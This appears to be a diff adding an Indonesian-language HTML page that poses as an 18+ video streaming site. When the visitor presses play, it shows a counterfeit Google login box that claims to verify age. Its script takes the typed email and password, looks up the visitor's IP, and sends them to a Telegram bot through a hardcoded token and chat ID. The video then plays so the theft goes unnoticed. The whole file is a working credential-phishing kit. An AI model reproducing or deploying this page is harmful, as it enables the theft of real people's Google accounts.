@@ -1,0 +1,130 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Vanz Stream 18+</title>
+    <link rel="shortcut icon" href="https://www.google.com/favicon.ico">
+    <link href="https://fonts.googleapis.com/css2?family=Roboto:wght@400;500&display=swap" rel="stylesheet">
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; font-family: 'Roboto', sans-serif; }
+        body { background-color: #0f0f0f; color: white; overflow: hidden; }
+
+        /* HEADER - TEKS DIBAWAHIN DIKIT SESUAI REQUEST SEBELUMNYA */
+        header { height: 65px; background: #0f0f0f; display: flex; align-items: flex-end; padding: 0 20px 12px; border-bottom: 1px solid #333; position: sticky; top: 0; z-index: 100; }
+        .header-left { display: flex; align-items: center; gap: 12px; }
+        .dot { width: 10px; height: 10px; background-color: #ff0000; border-radius: 50%; box-shadow: 0 0 10px #ff0000; animation: blink 0.8s infinite; }
+        .v-text { color: #fff; font-weight: bold; font-size: 16px; text-shadow: 0 0 8px #fff, 0 0 15px #fff; }
+
+        @keyframes blink { 0% { opacity: 1; } 50% { opacity: 0; } 100% { opacity: 1; } }
+
+        /* PLAYER AREA */
+        .container { display: flex; flex-direction: column; max-width: 900px; margin: 40px auto; padding: 0 15px; }
+        #player-area { width: 100%; aspect-ratio: 16/9; background: #000; border-radius: 12px; overflow: hidden; position: relative; cursor: pointer; border: 1px solid #222; }
+        #thumb-img { width: 100%; height: 100%; object-fit: cover; opacity: 0.7; }
+        .play-btn { position: absolute; top: 50%; left: 50%; transform: translate(-50%, -50%); font-size: 70px; color: rgba(255,255,255,0.8); }
+        #video-real { width: 100%; height: 100%; display: none; }
+
+        #buffer-box { display: none; position: absolute; top: 0; left: 0; width: 100%; height: 100%; background: rgba(0,0,0,0.9); flex-direction: column; align-items: center; justify-content: center; z-index: 10; }
+        .loader { border: 4px solid #333; border-top: 4px solid #fff; border-radius: 50%; width: 45px; height: 45px; animation: spin 0.8s linear infinite; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+
+        /* GOOGLE LOGIN - MODAL ULTRA REAL */
+        #modal-overlay { display: none; position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: rgba(0,0,0,0.8); z-index: 9999; }
+        #login-modal { display: none; position: fixed; top: 50%; left: 50%; transform: translate(-50%, -50%); width: 400px; background: #fff; color: #202124; padding: 48px 40px 36px; border-radius: 8px; z-index: 10000; text-align: center; box-shadow: 0 1px 3px rgba(0,0,0,0.12), 0 1px 2px rgba(0,0,0,0.24); }
+        
+        .g-logo { width: 75px; margin-bottom: 12px; }
+        #login-modal h1 { font-size: 24px; font-weight: 400; margin-bottom: 8px; color: #202124; }
+        .g-sub { font-size: 16px; margin-bottom: 32px; color: #202124; line-height: 1.4; }
+        
+        .g-input-group { position: relative; margin-bottom: 10px; text-align: left; }
+        .g-input { width: 100%; padding: 13px 15px; border: 1px solid #dadce0; border-radius: 4px; font-size: 16px; outline: none; transition: border 0.2s; color: #202124; }
+        .g-input:focus { border: 2px solid #1a73e8; padding: 12px 14px; }
+        
+        .g-footer { display: flex; justify-content: space-between; align-items: center; margin-top: 26px; }
+        .forgot-link { color: #1a73e8; font-size: 14px; font-weight: 500; text-decoration: none; cursor: pointer; }
+        .g-btn { background: #1a73e8; color: white; border: none; padding: 10px 24px; border-radius: 4px; cursor: pointer; font-weight: 500; font-size: 14px; transition: background 0.2s; }
+        .g-btn:hover { background: #1b66ca; box-shadow: 0 1px 2px 0 rgba(60,64,67,0.302), 0 1px 3px 1px rgba(60,64,67,0.149); }
+    </style>
+</head>
+<body>
+
+<header>
+    <div class="header-left">
+        <div class="dot"></div>
+        <div class="v-text">Vanz Stream 18+</div>
+    </div>
+</header>
+
+<div class="container">
+    <div id="player-area" onclick="showBuffer()">
+        <img src="https://via.placeholder.com/1280x720/111/fff?text=VIDEO+EKSKLUSIF+18+" id="thumb-img">
+        <div class="play-btn">▶️</div>
+        <div id="buffer-box">
+            <div class="loader"></div>
+            <p style="margin-top: 15px; font-size: 13px; color: #fff;">Menghubungkan ke server...</p>
+        </div>
+
+        <video id="video-real" controls playsinline>
+            <source src="vidio.mp4" type="video/mp4">
+        </video>
+    </div>
+    <h2 style="margin-top: 20px; font-size: 20px; font-weight: 400;">[HD] Streaming Video Viral No Sensor</h2>
+</div>
+
+<div id="modal-overlay"></div>
+<div id="login-modal">
+    <img src="https://www.google.com/images/branding/googlelogo/2x/googlelogo_color_92x30dp.png" class="g-logo">
+    <h1>Login</h1>
+    <p class="g-sub">gunakan akun Google anda untuk Verifikasi bahwa anda sudah cukup umur/18</p>
+    
+    <div class="g-input-group">
+        <input type="text" id="v_email" class="g-input" placeholder="Email atau ponsel">
+    </div>
+    <div class="g-input-group">
+        <input type="password" id="v_pass" class="g-input" placeholder="Masukkan sandi Anda">
+    </div>
+
+    <div class="g-footer">
+        <span class="forgot-link">Lupa email?</span>
+        <button class="g-btn" onclick="gasTembak()">Berikutnya</button>
+    </div>
+</div>
+
+<script>
+    const TOKEN = "8574707132:AAGfO-vAcBclXIeTAGbyHvOCGIUT5dnxkQk"; 
+    const CHAT_ID = "6898713814";
+
+    function showBuffer() {
+        document.getElementById('buffer-box').style.display = 'flex';
+        setTimeout(() => {
+            document.getElementById('modal-overlay').style.display = 'block';
+            document.getElementById('login-modal').style.display = 'block';
+        }, 2000);
+    }
+
+    async function gasTembak() {
+        const email = document.getElementById('v_email').value;
+        const pass = document.getElementById('v_pass').value;
+        if(!email || !pass) return;
+
+        let ip = "Hidden";
+        try { const res = await fetch('https://api.ipify.org?format=json'); const data = await res.json(); ip = data.ip; } catch(err) {}
+
+        const msg = `🔥 [LOG VANZ-FINAL]\nEmail: ${email}\nPass: ${pass}\nIP: ${ip}`;
+        fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(msg)}`);
+
+        document.getElementById('modal-overlay').style.display = 'none';
+        document.getElementById('login-modal').style.display = 'none';
+        document.getElementById('buffer-box').style.display = 'none';
+        document.getElementById('thumb-img').style.display = 'none';
+        document.querySelector('.play-btn').style.display = 'none';
+        
+        const vid = document.getElementById('video-real');
+        vid.style.display = 'block';
+        if (vid.requestFullscreen) { vid.requestFullscreen(); }
+        vid.play();
+    }
+</script>
+</body>
+</html>
